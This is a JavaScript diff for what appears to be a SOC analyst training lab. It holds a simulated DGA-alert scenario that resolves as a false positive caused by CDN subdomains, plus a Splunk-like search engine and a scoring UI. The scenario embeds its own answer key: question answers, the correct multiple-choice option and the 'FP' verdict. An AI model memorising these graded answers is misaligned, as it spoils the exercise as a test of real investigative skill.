+  id: 'INC-26-1113', title: 'Possible DGA Activity - High-Entropy Domains', rule: 'DNS - High Entropy / DGA-like Domain Queries (>20 unique per host)', severity: 'Low', difficulty: 'Beginner', time: T('2026-11-24 10:20:00'),
+  description: 'WS-MKT-033 queried more than 20 unique high-entropy domain names in 10 minutes, which may indicate malware using a Domain Generation Algorithm. Validate.',
+  entities: { 'Host': 'WS-MKT-033 (10.10.18.33)', 'User': 'emurphy' },
+  events() {
+    const out = [], r = rng(131), ip = '10.10.18.33', h = 'WS-MKT-033';
+    const rand = n => { let s = ''; const c = 'abcdefghijklmnopqrstuvwxyz0123456789'; for (let i = 0; i < n; i++) s += c[Math.floor(r() * c.length)]; return s; };
+    const teams = 'C:\\Program Files\\WindowsApps\\MSTeams_24295.605.3225.8804_x64__8wekyb3d8bbwe\\ms-teams.exe', chrome = 'C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe';
+    for (let i = 0; i < 26; i++) {
+      const t = T('2026-11-24 10:10:00') + Math.floor(r() * 600000); const cf = i < 18; const q = cf ? 'd' + rand(13) + '.cloudfront.net' : 'a' + rand(9) + '.akamaihd.net'; const img = i < 20 ? teams : chrome;
+      out.push({ _time: t, index: 'dns', sourcetype: 'ms:dns', host: 'NW-DC01', src_ip: ip, query: q, record_type: 'A', answer: (cf ? '13.224.' : '23.45.') + Math.floor(r() * 255) + '.' + Math.floor(r() * 255), reply_code: 'NOERROR' });
+      out.push({ _time: t, index: 'edr', sourcetype: 'sysmon', host: h, EventCode: 22, Image: img, QueryName: q, QueryResults: 'type: 5 ' + q, User: 'NORTHWIND\\emurphy' });
+      out.push({ _time: t + 400, index: 'proxy', sourcetype: 'zscaler:web', host: 'zscaler', user: 'emurphy', src_ip: ip, src_host: h, url: 'https://' + q + '/static/' + rand(6) + '.js', dest_host: q, http_method: 'GET', status: 200, action: 'allowed', category: 'Content Delivery Networks', bytes_out: 600, bytes_in: 20000 + Math.floor(r() * 300000), user_agent: img === teams ? 'Mozilla/5.0 (Windows NT 10.0) Teams/24295.605' : 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0' });
+    }
+    return out.concat(noise(1313, T('2026-11-24 09:50:00'), T('2026-11-24 10:40:00'), 50));
+  },
+  hints: ['Which process issued the lookups? index=edr host=WS-MKT-033 EventCode=22 | stats count by Image', 'Group by parent domain: index=dns src_ip=10.10.18.33 | stats count by query (look at the suffixes) ... then index=threatintel cloudfront.net', 'Did the domains resolve and serve content? index=proxy src_host=WS-MKT-033 | stats count by category status'],
+  questions: [
+    { q: 'Which parent domain accounts for most of the queries?', type: 'text', answers: ['cloudfront.net'] },
+    { q: 'Which process (file name) issued most of the DNS queries?', type: 'text', answers: ['ms-teams.exe'] },
+    { q: 'What proxy category were the destinations?', type: 'text', answers: ['content delivery networks', 'cdn'] },
+    { q: 'Best follow-up?', type: 'mc', options: ['Isolate WS-MKT-033 and reimage', 'Close as FP; tune the DGA rule to score only the registrable domain and allowlist major CDN parent domains', 'Block cloudfront.net at the proxy', 'Escalate to threat intel'], answer: 1 },
+  ],
+  verdict: 'FP',
+  debrief: 'The "random" names are CloudFront (dXXXXXXXXXXXX.cloudfront.net) and Akamai subdomains, queried by signed ms-teams.exe and chrome.exe. They resolved to Amazon (13.224.x) and Akamai (23.45.x) ranges, returned normal static content, and are categorized as Content Delivery Networks with benign reputation. Real DGA malware usually produces many NXDOMAIN responses across random registrable domains, not random subdomains of one CDN. The rule scored the full FQDN, so this is a False Positive. Tune it to compute entropy on the registered domain, weight NXDOMAIN rate, and allowlist major CDN parents.',
+});
+
+function fmtTime(ms) { return new Date(ms - 5 * 3600000).toISOString().replace('T', ' ').slice(0, 19); }
+
+// ===================== SEARCH ENGINE (SPL-like) =====================
+const META = ['_time', 'index', 'sourcetype', 'host'];
+function getField(e, name) {
+  if (name in e) return e[name];
+  const ln = name.toLowerCase();
+  for (const k in e) if (k.toLowerCase() === ln) return e[k];
+  return undefined;
+}
+function rawOf(e) {
+  if (e._raw) return e._raw;
+  const parts = Object.keys(e).filter(k => !k.startsWith('_') && !['index', 'sourcetype', 'host'].includes(k)).map(k => { const v = String(e[k]); return k + '=' + (/[\s,"]/.test(v) ? '"' + v.replace(/"/g, '\\"') + '"' : v); });
+  e._raw = fmtTime(e._time) + ' host=' + e.host + ' ' + parts.join(' ');
+  return e._raw;
+}
+function wildRe(v) { return new RegExp('^' + v.replace(/[.+?^${}()|[\]\\]/g, '\\$&').replace(/\*/g, '.*') + '$', 'i'); }
+function splitPipes(q) {
+  const out = []; let cur = '', inq = false;
+  for (let i = 0; i < q.length; i++) { const c = q[i]; if (c === '"' && q[i - 1] !== '\\') inq = !inq; if (c === '|' && !inq) { out.push(cur); cur = ''; } else cur += c; }
+  out.push(cur); return out.map(s => s.trim());
+}
+function tokenizeSearch(s) {
+  const toks = []; let i = 0;
+  while (i < s.length) {
+    const c = s[i];
+    if (/\s|\(|\)/.test(c)) { i++; continue; }
+    let w = '';
+    while (i < s.length && !/\s/.test(s[i])) {
+      if (s[i] === '"') { let j = i + 1; while (j < s.length && !(s[j] === '"' && s[j - 1] !== '\\')) j++; w += s.slice(i, j + 1); i = j + 1; }
+      else if ((s[i] === '(' || s[i] === ')') && !w.includes('=')) { i++; }
+      else { w += s[i]; i++; }
+    }
+    if (w) toks.push(w.replace(/\)+$/, m => w.includes('"') ? m : ''));
+  }
+  return toks;
+}
+const unq = v => (v.length >= 2 && v[0] === '"' && v[v.length - 1] === '"') ? v.slice(1, -1).replace(/\\"/g, '"') : v;
+function parseTerm(w) {
+  const m = w.match(/^([\w.:\-]+)\s*(!=|>=|<=|==|=|>|<)(.*)$/);
+  if (m && !w.startsWith('"')) return { kind: 'field', field: m[1], op: m[2] === '==' ? '=' : m[2], value: unq(m[3]) };
+  return { kind: 'text', value: unq(w) };
+}
+function parseSearch(s) {
+  const toks = tokenizeSearch(s), clauses = []; let neg = false, or = false;
+  for (const w of toks) {
+    const U = w.toUpperCase();
+    if (U === 'AND') continue;
+    if (U === 'OR') { or = true; continue; }
+    if (U === 'NOT') { neg = true; continue; }
+    const t = parseTerm(w); t.neg = neg; neg = false;
+    if (or && clauses.length) clauses[clauses.length - 1].push(t); else clauses.push([t]);
+    or = false;
+  }
+  return clauses;
+}
+function termMatch(t, e) {
+  let r;
+  if (t.kind === 'text') {
+    const raw = rawOf(e).toLowerCase(), v = t.value.toLowerCase();
+    if (v === '*') r = true;
+    else if (v.includes('*')) r = new RegExp(v.replace(/[.+?^${}()|[\]\\]/g, '\\$&').replace(/\*/g, '.*'), 'i').test(raw);
+    else r = raw.includes(v);
+  } else {
+    let fv = t.field === '_time' ? e._time : getField(e, t.field);
+    if (t.field.toLowerCase() === 'index' && t.value === '*') r = true;
+    else if (t.op === '=' || t.op === '!=') {
+      let m;
+      if (fv === undefined || fv === null) m = false;
+      else if (t.value === '*') m = true;
+      else m = wildRe(t.value).test(String(fv));
+      r = t.op === '=' ? m : (fv !== undefined && !m);
+    } else {
+      const a = Number(fv), b = Number(t.value);
+      if (fv === undefined || isNaN(a) || isNaN(b)) r = false;
+      else r = t.op === '>' ? a > b : t.op === '<' ? a < b : t.op === '>=' ? a >= b : a <= b;
+    }
+  }
+  return t.neg ? !r : r;
+}
+function filterRows(s, rows) {
+  const cl = parseSearch(s);
+  if (!cl.length) return rows;
+  return rows.filter(e => cl.every(g => g.some(t => termMatch(t, e))));
+}
+const isNum = v => v !== '' && v !== null && v !== undefined && !Array.isArray(v) && !isNaN(Number(v));
+function splitFields(s) { return s.split(/[\s,]+/).filter(Boolean); }
+function cmp(a, b) { if (isNum(a) && isNum(b)) return Number(a) - Number(b); return String(a ?? '').localeCompare(String(b ?? '')); }
+
+function runQuery(q, events) {
+  q = q.trim();
+  if (!q) throw new Error('Enter a search. Example: index=vpn action=failure | stats count by user');
+  const parts = splitPipes(q);
+  let first = parts[0].replace(/^search\s+/i, '');
+  let rows = filterRows(first, events).slice().sort((a, b) => b._time - a._time);
+  let mode = 'events', cols = null;
+  for (const p of parts.slice(1)) {
+    const m = p.match(/^(\w+)\s*([\s\S]*)$/); if (!m) throw new Error('Empty command after pipe');
+    const cmd = m[1].toLowerCase(), args = m[2].trim();
+    switch (cmd) {
+      case 'search': case 'where': rows = filterRows(cmd === 'where' ? args.replace(/==/g, '=') : args, rows); break;
+      case 'head': rows = rows.slice(0, parseInt(args) || 10); break;
+      case 'tail': rows = rows.slice(-(parseInt(args) || 10)).reverse(); break;
+      case 'reverse': rows = rows.slice().reverse(); break;
+      case 'dedup': { const fs = splitFields(args).filter(f => !/^\d+$/.test(f)), seen = new Set(); rows = rows.filter(r => { const vals = fs.map(f => f === '_time' ? r._time : getField(r, f)); if (vals.some(v => v === undefined)) return false; const k = JSON.stringify(vals); if (seen.has(k)) return false; seen.add(k); return true; }); break; }
+      case 'sort': {
+        let a = args.replace(/^\d+\s+/, ''); const lim = (args.match(/^(\d+)\s+/) || [])[1];
+        const keys = []; a.split(/[\s,]+/).filter(Boolean).forEach(tk => { if (/^(asc|desc|d)$/i.test(tk)) { if (keys.length && /^d/i.test(tk)) keys[keys.length - 1].d = -1; return; } if (tk === '-' || tk === '+') { keys.push({ pending: tk }); return; } let d = 1; if (tk[0] === '-') { d = -1; tk = tk.slice(1); } else if (tk[0] === '+') tk = tk.slice(1); const last = keys[keys.length - 1]; if (last && last.pending) { last.f = tk; last.d = last.pending === '-' ? -1 : 1; delete last.pending; } else keys.push({ f: tk, d }); });
+        rows = rows.slice().sort((x, y) => { for (const k of keys) { const c = cmp(k.f === '_time' ? x._time : getField(x, k.f), k.f === '_time' ? y._time : getField(y, k.f)); if (c) return c * k.d; } return 0; });
+        if (lim) rows = rows.slice(0, +lim); break;
+      }
+      case 'table': case 'fields': {
+        if (cmd === 'fields' && args.startsWith('-')) { const rm = splitFields(args.slice(1)); cols = (cols || allFields(rows)).filter(c => !rm.includes(c)); mode = 'table'; break; }
+        const fs = splitFields(args), avail = allFields(rows, true); const out = [];
+        fs.forEach(f => { if (f.includes('*')) { const re = wildRe(f); avail.filter(a => re.test(a)).forEach(a => out.includes(a) || out.push(a)); } else { const real = avail.find(a => a.toLowerCase() === f.toLowerCase()) || f; if (!out.includes(real)) out.push(real); } });
+        cols = out; mode = 'table'; break;
+      }
+      case 'rename': { const re = /([\w.()]+)\s+as\s+([\w.]+)/gi; let mm; const ren = []; while ((mm = re.exec(args))) ren.push([mm[1], mm[2]]); rows = rows.map(r => { const o = Object.assign({}, r); delete o._raw; ren.forEach(([a, b]) => { const v = getField(o, a); if (v !== undefined) { for (const k in o) if (k.toLowerCase() === a.toLowerCase()) delete o[k]; o[b] = v; } }); return o; }); if (cols) cols = cols.map(c => { const f = ren.find(x => x[0].toLowerCase() === c.toLowerCase()); return f ? f[1] : c; }); break; }
+      case 'eval': {
+        const mm = args.match(/^([\w.]+)\s*=\s*([\s\S]+)$/); if (!mm) throw new Error('eval syntax: eval newfield=expression');
+        rows = rows.map(r => { const o = Object.assign({}, r); delete o._raw; o[mm[1]] = evalExpr(mm[2], r); return o; }); if (cols && !cols.includes(mm[1])) cols.push(mm[1]); break;
+      }
+      case 'delta': {
+        const mm = args.match(/^([\w.]+)(?:\s+as\s+([\w.]+))?/i); if (!mm) throw new Error('delta syntax: delta field as newfield');
+        const f = mm[1], nf = mm[2] || 'delta(' + f + ')'; let prev;
+        rows = rows.map(r => { const o = Object.assign({}, r); delete o._raw; const v = f === '_time' ? r._time / 1000 : Number(getField(r, f)); if (prev !== undefined && !isNaN(v)) o[nf] = Math.round((v - prev) * 100) / 100; prev = v; return o; });
+        if (cols && !cols.includes(nf)) cols.push(nf); break;
+      }
+      case 'stats': { const res = doStats(args, rows); rows = res.rows; cols = res.cols; mode = 'table'; break; }
+      case 'top': case 'rare': {
+        let a = args, lim = 10; a = a.replace(/limit\s*=\s*(\d+)/i, (x, n) => { lim = +n; return ''; }).trim();
+        const [fpart, bpart] = a.split(/\s+by\s+/i); const fs = splitFields(fpart), bys = bpart ? splitFields(bpart) : [];
+        const res = doStats('count by ' + bys.concat(fs).join(','), rows); const tot = {};
+        res.rows.forEach(r => { const k = bys.map(b => r[b]).join('|'); tot[k] = (tot[k] || 0) + r.count; });
+        res.rows.forEach(r => r.percent = Math.round(r.count / tot[bys.map(b => r[b]).join('|')] * 10000) / 100);
+        res.rows.sort((x, y) => cmd === 'top' ? y.count - x.count : x.count - y.count); rows = res.rows.slice(0, bys.length ? undefined : lim); cols = bys.concat(fs, ['count', 'percent']); mode = 'table'; break;
+      }
+      default: throw new Error(`Unknown command "${cmd}". Supported: search, where, stats, table, fields, sort, head, tail, dedup, top, rare, rename, eval, delta, reverse`);
+    }
+  }
+  if (mode === 'events' && cols) mode = 'table';
+  return { mode, rows, cols };
+}
+function allFields(rows, withTime) {
+  const s = new Set(withTime ? ['_time'] : []);
+  rows.slice(0, 2000).forEach(r => Object.keys(r).forEach(k => { if (k !== '_raw') s.add(k); }));
+  return [...s];
+}
+function evalExpr(expr, row) {
+  const fns = { round: (x, n) => { const p = 10 ** (n || 0); return Math.round(x * p) / p; }, lower: x => String(x).toLowerCase(), upper: x => String(x).toUpperCase(), len: x => String(x ?? '').length, tostring: x => String(x), tonumber: x => Number(x), strftime: x => fmtTime(x * 1000), abs: Math.abs };
+  const js = expr.replace(/"(?:[^"\\]|\\.)*"|[A-Za-z_][\w.]*/g, id => {
+    if (id[0] === '"') return id;
+    if (fns[id]) return 'F.' + id;
+    if (id === '_time') return String(row._time / 1000);
+    const v = getField(row, id); return isNum(v) ? String(Number(v)) : JSON.stringify(v ?? null);
+  });
+  if (/[;=`\[\]{}]|=>/.test(js.replace(/"(?:[^"\\]|\\.)*"/g, '').replace(/[<>!=]=/g, ''))) throw new Error('Unsupported eval expression');
+  try { return Function('F', '"use strict";return (' + js + ')')(fns); } catch (e) { throw new Error('eval error: ' + e.message); }
+}
+function doStats(args, rows) {
+  const mm = args.match(/^([\s\S]*?)(?:\s+by\s+([\s\S]+))?$/i);
+  const by = mm[2] ? splitFields(mm[2]) : [];
+  const re = /(count|dc|distinct_count|sum|avg|mean|min|max|values|list|earliest|latest|range)(?:\(([^)]*)\))?(?:\s+as\s+([\w.]+))?/gi;
+  const aggs = []; let a;
+  while ((a = re.exec(mm[1]))) aggs.push({ fn: a[1].toLowerCase(), f: (a[2] || '').trim(), as: a[3] || (a[1].toLowerCase() + (a[2] ? '(' + a[2].trim() + ')' : '')) });
+  if (!aggs.length) throw new Error('stats needs a function, e.g. stats count by user');
+  const groups = new Map();
+  for (const r of rows) {
+    const vals = by.map(b => b === '_time' ? fmtTime(r._time) : getField(r, b));
+    if (vals.some(v => v === undefined)) continue;
+    const k = JSON.stringify(vals); if (!groups.has(k)) groups.set(k, { vals, rows: [] }); groups.get(k).rows.push(r);
+  }
+  if (!by.length && !groups.size) groups.set('[]', { vals: [], rows: [] });
+  const out = [];
+  for (const g of groups.values()) {
+    const o = {}; by.forEach((b, i) => o[b] = g.vals[i]);
+    for (const ag of aggs) {
+      const get = r => ag.f === '_time' ? r._time : getField(r, ag.f);
+      const vs = ag.f ? g.rows.map(get).filter(v => v !== undefined) : g.rows;
+      const nums = vs.map(Number).filter(n => !isNaN(n));
+      let v;
+      switch (ag.fn) {
+        case 'count': v = vs.length; break;
+        case 'dc': case 'distinct_count': v = new Set(vs.map(String)).size; break;
+        case 'sum': v = nums.reduce((x, y) => x + y, 0); break;
+        case 'avg': case 'mean': v = nums.length ? Math.round(nums.reduce((x, y) => x + y, 0) / nums.length * 100) / 100 : ''; break;
+        case 'min': v = nums.length ? Math.min(...nums) : ''; break;
+        case 'max': v = nums.length ? Math.max(...nums) : ''; break;
+        case 'range': v = nums.length ? Math.max(...nums) - Math.min(...nums) : ''; break;
+        case 'values': v = [...new Set(vs.map(String))].sort(); break;
+        case 'list': v = vs.map(String).slice(0, 100); break;
+        case 'earliest': case 'latest': { const ts = g.rows.map(r => r._time); v = fmtTime(ag.fn === 'earliest' ? Math.min(...ts) : Math.max(...ts)); if (ag.f && ag.f !== '_time') { const srt = g.rows.slice().sort((x, y) => x._time - y._time); const r = ag.fn === 'earliest' ? srt[0] : srt[srt.length - 1]; v = getField(r, ag.f); } break; }
+      }
+      if (['min', 'max', 'range'].includes(ag.fn) && ag.f === '_time' && v !== '') v = ag.fn === 'range' ? v / 1000 : fmtTime(v);
+      o[ag.as] = v;
+    }
+    out.push(o);
+  }
+  out.sort((x, y) => { for (const b of by) { const c = cmp(x[b], y[b]); if (c) return c; } return 0; });
+  return { rows: out, cols: by.concat(aggs.map(a => a.as)) };
+}
+
+// ===================== UI =====================
+const GLOBAL_EVENTS = buildGlobal();
+const DATA = {}; // id -> events
+const STORE_KEY = 'nwsiem_lab_v1';
+let ST = loadState();
+let CUR = null; // current scenario
+let TAB = 'overview';
+const SESS = {}; // per-incident search session {q, res, page, view, err, ms}
+const VERDICTS = { TP: 'True Positive', BTP: 'Benign True Positive', FP: 'False Positive' };
+const SEVC = { Critical: 'sev-crit', High: 'sev-high', Medium: 'sev-med', Low: 'sev-low' };
+
+function loadState() { try { return Object.assign({ analyst: '', results: {}, notes: {}, hints: {}, status: {}, history: {} }, JSON.parse(localStorage.getItem(STORE_KEY) || '{}')); } catch (e) { return { analyst: '', results: {}, notes: {}, hints: {}, status: {}, history: {} }; } }
+function save() { try { localStorage.setItem(STORE_KEY, JSON.stringify(ST)); } catch (e) { } }
+const esc = s => String(s ?? '').replace(/[&<>"']/g, c => ({ '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;' }[c]));
+const $ = s => document.querySelector(s);
+function evs(s) { if (!DATA[s.id]) DATA[s.id] = s.events().concat(GLOBAL_EVENTS).map(e => { rawOf(e); return e; }); return DATA[s.id]; }
+function statusOf(s) { return ST.results[s.id] ? 'Closed' : (ST.status[s.id] || 'New'); }
+
+// ---------- Header / Queue ----------
+function renderHeader() {
+  const done = SCENARIOS.filter(s => ST.results[s.id]);
+  const total = done.reduce((a, s) => a + ST.results[s.id].score, 0);
+  $('#hdr-score').innerHTML = `<b>${total}</b> / ${SCENARIOS.length * 100} pts`;
+  $('#hdr-prog').innerHTML = `${done.length}/${SCENARIOS.length} closed`;
+  $('#hdr-bar').style.width = (done.length / SCENARIOS.length * 100) + '%';
+  $('#analyst').value = ST.analyst || '';
+}
+function renderQueue() {
+  const f = $('#qfilter').value;
+  const sevOrder = { Critical: 0, High: 1, Medium: 2, Low: 3 };
+  const list = SCENARIOS.slice().sort((a, b) => sevOrder[a.severity] - sevOrder[b.severity] || b.time - a.time).filter(s => f === 'All' || statusOf(s) === f);
+  $('#queue').innerHTML = list.map(s => {
+    const st = statusOf(s), r = ST.results[s.id];
+    return `<div class="qitem ${CUR && CUR.id === s.id ? 'active' : ''}" onclick="openInc('${s.id}')">
+      <div class="qtop"><span class="sev ${SEVC[s.severity]}">${s.severity}</span><span class="qid">${s.id}</span><span class="st st-${st.replace(' ', '')}">${st}${r ? ' · ' + r.score : ''}</span></div>
+      <div class="qtitle">${esc(s.title)}</div>
+      <div class="qmeta">${fmtTime(s.time)} · ${s.difficulty}</div></div>`;
+  }).join('') || '<div class="empty">No incidents match.</div>';
+}
+function openInc(id) {
+  CUR = SCENARIOS.find(s => s.id === id);
+  if (!ST.results[id] && !ST.status[id]) { ST.status[id] = 'In Progress'; save(); }
+  if (!SESS[id]) SESS[id] = { q: '', res: null, page: 0, view: 'events', err: '', ms: 0, sortCol: null, sortDir: 1 };
+  TAB = ST.results[id] ? 'determination' : 'overview';
+  renderAll();
+}
+function renderAll() { renderHeader(); renderQueue(); renderMain(); }
+
+// ---------- Main ----------
+function renderMain() {
+  if (!CUR) return renderHome();
+  const s = CUR, st = statusOf(s);
+  const tabs = [['overview', 'Overview'], ['search', 'Search'], ['tools', 'Tools'], ['notes', 'Notes'], ['determination', ST.results[s.id] ? 'Debrief' : 'Determination']];
+  $('#main').innerHTML = `
+  <div class="inchead">
+    <div><div class="incid">${s.id} <span class="sev ${SEVC[s.severity]}">${s.severity}</span> <span class="st st-${st.replace(' ', '')}">${st}</span> <span class="diff">${s.difficulty}</span></div>
+    <h2>${esc(s.title)}</h2><div class="rule">Correlation search: ${esc(s.rule)}</div></div>
+  </div>
+  <div class="tabs">${tabs.map(t => `<button class="tab ${TAB === t[0] ? 'on' : ''}" onclick="setTab('${t[0]}')">${t[1]}</button>`).join('')}</div>
+  <div id="tabbody"></div>`;
+  ({ overview: renderOverview, search: renderSearch, tools: renderTools, notes: renderNotes, determination: renderDetermination })[TAB]();
+}
+function setTab(t) { TAB = t; renderMain(); }
+
+function renderHome() {
+  const c = k => SCENARIOS.filter(s => s.severity === k).length;
+  const sc = k => SCENARIOS.filter(s => statusOf(s) === k).length;
+  $('#main').innerHTML = `<div class="home">
+   <h2>Welcome to the Northwind Industries SOC</h2>
+   <p>You're a Tier 1/2 analyst on shift. ${SCENARIOS.length} notable events are in your queue. For each incident, <b>review the alert</b>, <b>hunt in the SIEM</b> with the search language, <b>answer the investigation questions</b>, and <b>make a determination</b>. Your score and debrief appear when you close each incident.</p>
+   <div class="cards">
+     <div class="card"><div class="big crit">${c('Critical')}</div>Critical</div><div class="card"><div class="big high">${c('High')}</div>High</div>
+     <div class="card"><div class="big med">${c('Medium')}</div>Medium</div><div class="card"><div class="big low">${c('Low')}</div>Low</div>
+     <div class="card"><div class="big">${sc('New')}</div>New</div><div class="card"><div class="big">${sc('In Progress')}</div>In Progress</div><div class="card"><div class="big">${sc('Closed')}</div>Closed</div>
+   </div>
+   <h3>Determinations</h3>
+   <table class="tbl small"><tr><th>True Positive (TP)</th><td>The detection fired on real malicious or unauthorized activity. Escalate and respond.</td></tr>
+   <tr><th>Benign True Positive (BTP)</th><td>The detection logic worked and the activity happened, but it is authorized or expected (approved change, sanctioned tool). Close and tune.</td></tr>
+   <tr><th>False Positive (FP)</th><td>The detection's premise is wrong. The suspected behavior didn't actually happen (bad enrichment, flawed logic). Close and fix the rule.</td></tr></table>
+   <h3>Scoring</h3><p>Determination = 40 pts · Investigation questions = 60 pts (split evenly) · Each hint revealed = −5 pts.</p>
+   <h3>Data sources available in every incident</h3>
+   <p><code>index=assets</code> CMDB · <code>index=identity</code> AD users · <code>index=threatintel</code> indicators · <code>index=itsm</code> changes/problems · <code>index=hr</code> HR events, plus incident-specific telemetry (vpn, mfa, azuread, o365, email, proxy, dns, firewall, edr, powershell, wineventlog, web, waf, dlp, ot, dhcp, network).</p>
+   <p class="muted">Pick an incident from the queue to begin. Open <b>Search Guide</b> (top right) for the query language reference.</p></div>`;
+}
+
+function renderOverview() {
+  const s = CUR, ev = evs(s), idx = {};
+  ev.forEach(e => idx[e.index] = (idx[e.index] || 0) + 1);
+  const used = ST.hints[s.id] || 0;
+  $('#tabbody').innerHTML = `<div class="grid2">
+   <div class="panel"><h3>Alert Description</h3><p>${esc(s.description)}</p>
+     <table class="tbl small"><tr><th>Triggered</th><td>${fmtTime(s.time)} ET</td></tr><tr><th>Rule</th><td>${esc(s.rule)}</td></tr>
+     ${Object.entries(s.entities).map(([k, v]) => `<tr><th>${esc(k)}</th><td><code>${esc(v)}</code></td></tr>`).join('')}</table>
+     <h3>Analyst Workflow</h3><ol class="wf"><li>Validate the alert. Is the activity real?</li><li>Scope it: who, what, where, when, and how many?</li><li>Enrich with assets, identity, threat intel, ITSM, and HR</li><li>Build a timeline and look for what happened <i>before</i> and <i>after</i></li><li>Answer the questions and make your determination</li></ol></div>
+   <div class="panel"><h3>Data Sources (click to explore)</h3><div class="idxlist">${Object.entries(idx).sort().map(([k, n]) => `<button class="idx" onclick="quick('index=${k} | head 100')"><b>${k}</b><span>${n}</span></button>`).join('')}</div>
+     <h3>Hints <span class="muted">(−5 pts each)</span></h3>
+     ${s.hints.map((h, i) => i < used ? `<div class="hint"><b>Hint ${i + 1}:</b> ${esc(h)}</div>` : '').join('')}
+     ${used < s.hints.length && !ST.results[s.id] ? `<button class="btn ghost" onclick="useHint()">Reveal hint ${used + 1} of ${s.hints.length}</button>` : ''}
+   </div></div>`;
+}
+function useHint() { if (!confirm('Reveal a hint? This costs 5 points on this incident.')) return; ST.hints[CUR.id] = (ST.hints[CUR.id] || 0) + 1; save(); renderOverview(); }
+function quick(q) { SESS[CUR.id].q = q; TAB = 'search'; renderMain(); doSearch(); }
+
+// ---------- Search ----------
+function renderSearch() {
+  const ss = SESS[CUR.id], hist = ST.history[CUR.id] || [];
+  $('#tabbody').innerHTML = `<div class="searchbar">
+     <textarea id="q" spellcheck="false" placeholder='index=vpn action=failure | stats count by user, src_ip    (Enter to run, Shift+Enter for a new line)'>${esc(ss.q)}</textarea>
+     <div class="sbtns"><select class="tp" title="Lab data is pre-scoped to the incident"><option>All time (incident scope)</option></select><button class="btn" onclick="doSearch()">Search</button></div>
+   </div>
+   <div class="srow"><span class="muted">History:</span> <select id="hist" onchange="if(this.value){SESS[CUR.id].q=this.value;renderSearch();}"><option value="">Recent searches (${hist.length})</option>${hist.map(h => `<option value="${esc(h)}">${esc(h.length > 110 ? h.slice(0, 110) + '…' : h)}</option>`).join('')}</select>
+     <button class="btn ghost sm" onclick="pinSearch()">📌 Pin search to notes</button></div>
+   <div id="results"></div>`;
+  const q = $('#q');
+  q.addEventListener('keydown', e => { if (e.key === 'Enter' && !e.shiftKey) { e.preventDefault(); doSearch(); } });
+  q.addEventListener('input', () => ss.q = q.value);
+  renderResults();
+}
+function doSearch() {
+  const ss = SESS[CUR.id]; const qel = $('#q'); if (qel) ss.q = qel.value;
+  const t0 = performance.now();
+  try { ss.res = runQuery(ss.q, evs(CUR)); ss.err = ''; } catch (e) { ss.res = null; ss.err = e.message; }
+  ss.ms = ((performance.now() - t0) / 1000).toFixed(3); ss.page = 0; ss.view = ss.res && ss.res.mode === 'table' ? 'table' : 'events'; ss.sortCol = null;
+  if (ss.q.trim()) { const h = ST.history[CUR.id] = (ST.history[CUR.id] || []).filter(x => x !== ss.q.trim()); h.unshift(ss.q.trim()); h.splice(25); save(); }
+  if (TAB !== 'search') { TAB = 'search'; renderMain(); } else renderResults();
+}
+function pinSearch() { const ss = SESS[CUR.id]; if (!ss.q) return; const n = ss.res ? ss.res.rows.length : 0; ST.notes[CUR.id] = (ST.notes[CUR.id] || '') + `\n[${new Date().toLocaleTimeString()}] SEARCH: ${ss.q}\n  -> ${n} result(s)\n`; save(); toast('Pinned to notes'); }
+const PAGE = 50;
+function renderResults() {
+  const ss = SESS[CUR.id], el = $('#results'); if (!el) return;
+  if (ss.err) { el.innerHTML = `<div class="err">⚠ ${esc(ss.err)}</div>`; return; }
+  if (!ss.res) { el.innerHTML = `<div class="empty">Run a search to see results. Tip: start broad (<code>index=* ${esc(Object.values(CUR.entities)[0].split(' ')[0])}</code>) and then narrow down.</div>`; return; }
+  const r = ss.res, n = r.rows.length;
+  const head = `<div class="rhead"><span><b>${n.toLocaleString()}</b> ${r.mode === 'events' ? 'events' : 'results'} <span class="muted">(${ss.ms}s)</span></span>
+     <span class="vtabs">${r.mode === 'events' ? `<button class="${ss.view === 'events' ? 'on' : ''}" onclick="SESS[CUR.id].view='events';renderResults()">Events</button>` : ''}<button class="${ss.view === 'table' ? 'on' : ''}" onclick="SESS[CUR.id].view='table';renderResults()">${r.mode === 'events' ? 'Table' : 'Statistics'}</button></span></div>`;
+  if (!n) { el.innerHTML = head + '<div class="empty">No results found. Check field names (case-insensitive), values, and wildcards (*).</div>'; return; }
+  if (ss.view === 'events' && r.mode === 'events') {
+    const pages = Math.ceil(n / PAGE), rows = r.rows.slice(ss.page * PAGE, ss.page * PAGE + PAGE);
+    el.innerHTML = head + `<div class="evwrap"><div class="fields" id="fields">${fieldSidebar(r.rows)}</div><div class="evlist">
+      ${rows.map((e, i) => `<div class="ev" id="ev${i}"><div class="evt" onclick="toggleEv(${i})"><span class="car">›</span><span class="evtime">${fmtTime(e._time)}</span><div class="raw">${hlRaw(e._raw)}</div></div>
+        <div class="evmeta">index=<a onclick="addTerm('index','${esc(e.index)}')">${esc(e.index)}</a> host=<a onclick="addTerm('host','${esc(e.host)}')">${esc(e.host)}</a> sourcetype=<a onclick="addTerm('sourcetype','${esc(e.sourcetype)}')">${esc(e.sourcetype)}</a></div>
+        <div class="evdetail" style="display:none">${evDetail(e)}</div></div>`).join('')}
+      ${pages > 1 ? `<div class="pager">${pager(ss.page, pages)}</div>` : ''}</div></div>`;
+  } else {
+    let cols = r.cols || allFields(r.rows, true).filter(c => c !== '_raw');
+    let rows = r.rows.slice();
+    if (ss.sortCol) rows.sort((a, b) => cmp(cellVal(a, ss.sortCol), cellVal(b, ss.sortCol)) * ss.sortDir);
+    const pages = Math.ceil(n / PAGE); rows = rows.slice(ss.page * PAGE, ss.page * PAGE + PAGE);
+    el.innerHTML = head + `<div class="tblwrap"><table class="tbl res"><thead><tr>${cols.map(c => `<th onclick="sortBy('${esc(c)}')">${esc(c)}${ss.sortCol === c ? (ss.sortDir > 0 ? ' ▲' : ' ▼') : ''}</th>`).join('')}</tr></thead>
+      <tbody>${rows.map(rw => `<tr>${cols.map(c => { const v = cellVal(rw, c); return `<td>${Array.isArray(v) ? v.map(esc).join('<br>') : esc(v ?? '')}</td>`; }).join('')}</tr>`).join('')}</tbody></table></div>
+      ${pages > 1 ? `<div class="pager">${pager(ss.page, pages)}</div>` : ''}`;
+  }
+}
+function cellVal(r, c) { if (c === '_time' && typeof r._time === 'number') return fmtTime(r._time); const v = getField(r, c); return v; }
+function sortBy(c) { const ss = SESS[CUR.id]; if (ss.sortCol === c) ss.sortDir *= -1; else { ss.sortCol = c; ss.sortDir = 1; } renderResults(); }
